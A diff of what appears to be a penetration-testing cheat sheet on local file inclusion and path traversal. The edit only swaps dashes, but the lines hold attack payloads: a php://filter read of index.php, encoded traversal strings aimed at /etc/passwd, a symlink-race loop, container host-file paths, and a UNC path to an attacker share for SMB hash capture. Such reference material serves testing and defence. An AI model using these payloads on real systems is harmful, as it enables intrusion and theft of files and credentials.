@@ -41,7 +41,7 @@ curl 'http://<t>/?page=php://filter/convert.base64-encode/resource=index.php' | 
 ## False positives / pitfalls
 - WAF/framework normalizes `../` → try encodings, `....//`, absolute paths, or a different param.
 - App sandboxes to a base dir → look for a symlink/upload you control to include.
-- 200 with generic page ≠ read — confirm the actual file bytes are in the response.
+- 200 with generic page ≠ read - confirm the actual file bytes are in the response.
 
 ## 2024-2025 additions
 
@@ -52,12 +52,12 @@ curl 'http://<t>/?page=php://filter/convert.base64-encode/resource=index.php' | 
 ### New bypass encodings / techniques
 - **Double/Unicode encoding**: `%252e%252e%252f` (double URL-encoded), `..%c0%af` (overlong UTF-8), `..%e0%80%af` (3-byte overlong).
 - **Path normalization confusion**: `/var/www/../../etc/passwd` vs `/var/www/././../../etc/passwd` vs `//etc/passwd`.
-- **Symlink race (TOCTOU)**: If app checks `realpath()` then opens — race with symlink swap. `while true; do ln -sf /etc/passwd /tmp/link; done` + rapid requests.
+- **Symlink race (TOCTOU)**: If app checks `realpath()` then opens - race with symlink swap. `while true; do ln -sf /etc/passwd /tmp/link; done` + rapid requests.
 - **Container / K8s paths**: `/proc/self/root/etc/passwd`, `/host/etc/passwd` (if hostPath mounted), `/var/lib/kubelet/pods/.../volumes/...`.
 
 ### Windows-specific
-- **Alternate Data Streams (ADS)**: `C:\windows\system32\drivers\etc\hosts:stream` — bypasses extension checks.
-- **UNC paths**: `\\attacker\share\file` — SMB relay / hash capture via LFI.
+- **Alternate Data Streams (ADS)**: `C:\windows\system32\drivers\etc\hosts:stream` - bypasses extension checks.
+- **UNC paths**: `\\attacker\share\file` - SMB relay / hash capture via LFI.
 - **Drive letter bypass**: `C:../../windows/win.ini` (relative to current dir).
 
 ### Tooling
